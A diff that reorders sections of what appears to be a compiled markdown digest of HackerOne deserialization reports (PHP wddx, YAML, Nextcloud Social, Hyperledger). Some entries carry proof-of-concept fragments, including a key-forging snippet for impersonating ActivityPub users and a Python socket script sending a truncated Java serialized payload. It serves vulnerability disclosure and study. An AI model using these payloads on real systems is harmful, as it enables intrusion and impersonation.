@@ -153,6 +153,33 @@ http://git.php.net/?p=php-src.git;a=commit;h=426aeb2808955ee3d3f52e0cfb102834cdb
         </data>
 ```
 
+## #161216 wddx_deserialize null dereference — ibb — $500 — Memory Corruption - Generic
+Source: `hackerone/reports/2019/161216.md` (https://hackerone.com/reports/161216)
+
+```
+https://github.com/php/php-src/blob/master/ext/wddx/wddx.c#L896
+
+                if (!strcmp((char *)name, EL_BINARY)) {
+                        zend_string *new_str = php_base64_decode(
+                                (unsigned char *)Z_STRVAL(ent1->data), Z_STRLEN(ent1->data));
+                        zval_ptr_dtor(&ent1->data);
+                        ZVAL_STR(&ent1->data, new_str);
+                }
+```
+
+```
+http://git.php.net/?p=php-src.git;a=commit;h=698a691724c0a949295991e5df091ce16f899e02
+```
+
+```
+                if (!strcmp((char *)name, EL_BINARY)) {
+                        zend_string *new_str = php_base64_decode(
+                                (unsigned char *)Z_STRVAL(ent1->data), Z_STRLEN(ent1->data));
+                        zval_ptr_dtor(&ent1->data);
+                        ZVAL_STR(&ent1->data, new_str);
+                }
+```
+
 ## #73257 PHP yaml_parse/yaml_parse_file/yaml_parse_url Unsafe Deserialization — ibb — $500 — None
 Source: `hackerone/reports/2015/73257.md` (https://hackerone.com/reports/73257)
 
@@ -184,33 +211,6 @@ yaml_parse_url('http://autosectools.com/yaml.txt');
     function __destruct() {
        echo 'destructor invoked';
     }
-```
-
-## #161216 wddx_deserialize null dereference — ibb — $500 — Memory Corruption - Generic
-Source: `hackerone/reports/2019/161216.md` (https://hackerone.com/reports/161216)
-
-```
-https://github.com/php/php-src/blob/master/ext/wddx/wddx.c#L896
-
-                if (!strcmp((char *)name, EL_BINARY)) {
-                        zend_string *new_str = php_base64_decode(
-                                (unsigned char *)Z_STRVAL(ent1->data), Z_STRLEN(ent1->data));
-                        zval_ptr_dtor(&ent1->data);
-                        ZVAL_STR(&ent1->data, new_str);
-                }
-```
-
-```
-http://git.php.net/?p=php-src.git;a=commit;h=698a691724c0a949295991e5df091ce16f899e02
-```
-
-```
-                if (!strcmp((char *)name, EL_BINARY)) {
-                        zend_string *new_str = php_base64_decode(
-                                (unsigned char *)Z_STRVAL(ent1->data), Z_STRLEN(ent1->data));
-                        zval_ptr_dtor(&ent1->data);
-                        ZVAL_STR(&ent1->data, new_str);
-                }
 ```
 
 ## #396954 Attacker can add arbitrary data to the blockchain without paying gas — rootstocklabs — - — Deserialization of Untrusted Data
@@ -458,6 +458,30 @@ response = requests.post(url, headers=headers, data=amf_payload, verify=False)
               '\xf9\x6a\x76\x7b\x7c\xde\x68\x4f\x76\xd8\xaa\x3d\x00\x00\x01\x5b\xb0\x4c\x1d\x81\x80\x01\x00';
 ```
 
+## #461308 Remote attacker can impersonate Social users via ActivityPub API — nextcloud — - — Deserialization of Untrusted Data
+Source: `hackerone/reports/2019/461308.md` (https://hackerone.com/reports/461308)
+
+```
+    // Use same key type and generation code as inside Nextcloud social
+    $res = openssl_pkey_new(
+            [
+                    "digest_alg"       => "rsa",
+                    "private_key_bits" => 2048,
+                    "private_key_type" => OPENSSL_KEYTYPE_RSA,
+            ]
+    );
+```
+
+```
+    openssl_pkey_export($res, $privateKey);
+    $publicKey = openssl_pkey_get_details($res)['key'];
+```
+
+```
+    // Generate a valid request
+    $data = "(request-target): post /nextcloud/index.php/apps/social/inbox";
+```
+
 ## #1702859 Unexpected deserialization in Kredis — rails — - — Deserialization of Untrusted Data
 Source: `hackerone/reports/2023/1702859.md` (https://hackerone.com/reports/1702859)
 
@@ -503,48 +527,6 @@ irb(main):003:0> json.value = abc
 
 irb(main):004:0> json.value
 => "abc"
-```
-
-## #461308 Remote attacker can impersonate Social users via ActivityPub API — nextcloud — - — Deserialization of Untrusted Data
-Source: `hackerone/reports/2019/461308.md` (https://hackerone.com/reports/461308)
-
-```
-    // Use same key type and generation code as inside Nextcloud social
-    $res = openssl_pkey_new(
-            [
-                    "digest_alg"       => "rsa",
-                    "private_key_bits" => 2048,
-                    "private_key_type" => OPENSSL_KEYTYPE_RSA,
-            ]
-    );
-```
-
-```
-    openssl_pkey_export($res, $privateKey);
-    $publicKey = openssl_pkey_get_details($res)['key'];
-```
-
-```
-    // Generate a valid request
-    $data = "(request-target): post /nextcloud/index.php/apps/social/inbox";
-```
-
-## #1739099 CVE-2017-5929: Hyperledger - Arbitrary Deserialization of Untrusted Data  — hyperledger — - — None
-Source: `hackerone/reports/2022/1739099.md` (https://hackerone.com/reports/1739099)
-
-```
-import socket
-import sys
-
-host = sys.argv[1]
-port = sys.argv[2]
-
-sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-print "Connecting to: " + host + ":" + port
-sock.connect((host, int(port)))
-print "Connected."
-
-payload = '\xac\xed\x00\x05\x73\x72\x00\x2e\x6a\x61\x76\x61\x78\x2e\x6d\x61\x6e\x61\x67\x65\x6d\x65\x6e\x74\x2e\x42\x61\x64\x41\x74\x74\x72\x69\x62\x75\x74\x65\x56\x61\x6c\x75\x65\x45\x78\x70\x45\x78\x63\x65\x70\x74\x69\x6f\x6e\xd4\xe7\xda\xab\x63\x2d\x46\x40\x02\x00\x01\x4c\x00\x03\x76\x61\x6c\x74\x00\x12\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x4f\x62\x6a\x65\x63\x74\x3b\x78\x72\x00\x13\x6a\x61\x76\x61\x2e\x6c\x61\x6e\x67\x2e\x45\x78\x63\x65\x70\x74\x69\x6f\x6e\xd0\xfd\x1f\x3e\x1a\x3b\x1c\xc4\x02\x00\x00\x78\x72\x00\x13\x6a\x61\x76\x61\x2e\x6c\x61\x6e\x67\x2e\x54\x68\x72\x6f\x77\x61\x62\x6c\x65\xd5\xc6\x35\x27\x39\x77\xb8\xcb\x03\x00\x04\x4c\x00\x05\x63\x61\x75\x73\x65\x74\x00\x15\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x54\x68\x72\x6f\x77\x61\x62\x6c\x65\x3b\x4c\x00\x0d\x64\x65\x74\x61\x69\x6c\x4d\x65\x73\x73\x61\x67\x65\x74\x00\x12\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x53\x74\x72\x69\x6e\x67\x3b\x5b\x00\x0a\x73\x74\x61\x63\x6b\x54\x72\x61\x63\x65\x74\x00\x1e\x5b\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x53\x74\x61\x63\x6b\x54\x72\x61\x63\x65\x45\x6c\x65\x6d\x65\x6e\x74\x3b\x4c\x00\x14\x73\x75\x70\x70\x72\x65\x73\x73\x65\x64\x45\x78\x63\x65\x70\x74\x69\x6f\x6e\x73\x74\x00\x10\x4c\x6a\x61\x76\x61\x2f\x75\x74\x69\x6c\x2f\x4c\x69\x73\x74\x3b\x7
 ```
 
 ## #1063039 Phar Deserialization Vulnerability via Logging Settings — concretecms — - — Deserialization of Untrusted Data
@@ -595,6 +577,24 @@ Source: `hackerone/reports/2021/1063039.md` (https://hackerone.com/reports/10630
         if (!$this->token->validate('update_logging')) {
             return $this->showError($this->token->getErrorMessage());
         }
+```
+
+## #1739099 CVE-2017-5929: Hyperledger - Arbitrary Deserialization of Untrusted Data  — hyperledger — - — None
+Source: `hackerone/reports/2022/1739099.md` (https://hackerone.com/reports/1739099)
+
+```
+import socket
+import sys
+
+host = sys.argv[1]
+port = sys.argv[2]
+
+sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+print "Connecting to: " + host + ":" + port
+sock.connect((host, int(port)))
+print "Connected."
+
+payload = '\xac\xed\x00\x05\x73\x72\x00\x2e\x6a\x61\x76\x61\x78\x2e\x6d\x61\x6e\x61\x67\x65\x6d\x65\x6e\x74\x2e\x42\x61\x64\x41\x74\x74\x72\x69\x62\x75\x74\x65\x56\x61\x6c\x75\x65\x45\x78\x70\x45\x78\x63\x65\x70\x74\x69\x6f\x6e\xd4\xe7\xda\xab\x63\x2d\x46\x40\x02\x00\x01\x4c\x00\x03\x76\x61\x6c\x74\x00\x12\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x4f\x62\x6a\x65\x63\x74\x3b\x78\x72\x00\x13\x6a\x61\x76\x61\x2e\x6c\x61\x6e\x67\x2e\x45\x78\x63\x65\x70\x74\x69\x6f\x6e\xd0\xfd\x1f\x3e\x1a\x3b\x1c\xc4\x02\x00\x00\x78\x72\x00\x13\x6a\x61\x76\x61\x2e\x6c\x61\x6e\x67\x2e\x54\x68\x72\x6f\x77\x61\x62\x6c\x65\xd5\xc6\x35\x27\x39\x77\xb8\xcb\x03\x00\x04\x4c\x00\x05\x63\x61\x75\x73\x65\x74\x00\x15\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x54\x68\x72\x6f\x77\x61\x62\x6c\x65\x3b\x4c\x00\x0d\x64\x65\x74\x61\x69\x6c\x4d\x65\x73\x73\x61\x67\x65\x74\x00\x12\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x53\x74\x72\x69\x6e\x67\x3b\x5b\x00\x0a\x73\x74\x61\x63\x6b\x54\x72\x61\x63\x65\x74\x00\x1e\x5b\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x53\x74\x61\x63\x6b\x54\x72\x61\x63\x65\x45\x6c\x65\x6d\x65\x6e\x74\x3b\x4c\x00\x14\x73\x75\x70\x70\x72\x65\x73\x73\x65\x64\x45\x78\x63\x65\x70\x74\x69\x6f\x6e\x73\x74\x00\x10\x4c\x6a\x61\x76\x61\x2f\x75\x74\x69\x6c\x2f\x4c\x69\x73\x74\x3b\x7
 ```
 
 ## #1189419 XMLRPC does not limit deserializable classes. — ruby — - — Deserialization of Untrusted Data
